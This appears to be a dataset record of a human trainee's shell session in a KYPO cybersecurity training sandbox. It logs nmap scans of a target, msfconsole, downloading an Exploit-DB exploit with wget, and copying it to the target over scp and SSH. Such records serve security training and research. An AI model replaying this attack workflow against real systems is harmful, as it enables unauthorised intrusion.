@@ -1,0 +1,191 @@
+{
+ "session_id": "svabensky-House_of_cards_2019-08-15_KYPO_Summer_School_sandbox-399-0",
+ "user": "",
+ "src_ip": "",
+ "src_port": 0,
+ "started_epoch": 1565797154.370508,
+ "mode": "exec",
+ "commands": [
+  {
+   "index": 0,
+   "text": ".nmap -A 172.18.1.5",
+   "t_start": 0.0,
+   "t_enter": 0.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 1,
+   "text": "nmap -A 172.18.1.5",
+   "t_start": 3.0421130657196045,
+   "t_enter": 3.0421130657196045,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 2,
+   "text": "msfconsole ",
+   "t_start": 129.11014699935913,
+   "t_enter": 129.11014699935913,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 3,
+   "text": "nmap -A 172.18.1.5",
+   "t_start": 263.52310609817505,
+   "t_enter": 263.52310609817505,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 4,
+   "text": "ip a",
+   "t_start": 491.76041197776794,
+   "t_enter": 491.76041197776794,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 5,
+   "text": "ssh alice@172.18.1.5 -X",
+   "t_start": 1139.379868030548,
+   "t_enter": 1139.379868030548,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 6,
+   "text": "ping 8.8.8.8",
+   "t_start": 1809.6855299472809,
+   "t_enter": 1809.6855299472809,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 7,
+   "text": "host exploit-db.com",
+   "t_start": 1897.6445109844208,
+   "t_enter": 1897.6445109844208,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 8,
+   "text": "host www.exploit-db.com",
+   "t_start": 1947.4353051185608,
+   "t_enter": 1947.4353051185608,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 9,
+   "text": "nano /etc/host",
+   "t_start": 1975.4146280288696,
+   "t_enter": 1975.4146280288696,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 10,
+   "text": "nano /etc/hosts",
+   "t_start": 1977.7275149822235,
+   "t_enter": 1977.7275149822235,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 11,
+   "text": "wget http://exploit-db.com/download/45922",
+   "t_start": 2007.163083076477,
+   "t_enter": 2007.163083076477,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 12,
+   "text": "nano /etc/hosts",
+   "t_start": 2017.719561100006,
+   "t_enter": 2017.719561100006,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 13,
+   "text": "wget http://exploit-db.com/download/45922",
+   "t_start": 2033.3431079387665,
+   "t_enter": 2033.3431079387665,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 14,
+   "text": "less 45922 ",
+   "t_start": 2042.221295118332,
+   "t_enter": 2042.221295118332,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 15,
+   "text": "scp 45922 alice@172.18.1.5: ",
+   "t_start": 2070.04394698143,
+   "t_enter": 2070.04394698143,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 16,
+   "text": "ssh alice@172.18.1.5",
+   "t_start": 2074.8154470920563,
+   "t_enter": 2074.8154470920563,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 17,
+   "text": "ssh alice@172.18.1.5",
+   "t_start": 2242.5428760051727,
+   "t_enter": 2242.5428760051727,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 18,
+   "text": "ssh alice@172.18.1.5",
+   "t_start": 2334.8789401054382,
+   "t_enter": 2334.8789401054382,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 19,
+   "text": "s",
+   "t_start": 2542.7016830444336,
+   "t_enter": 2542.7016830444336,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  }
+ ],
+ "label": "human"
+}
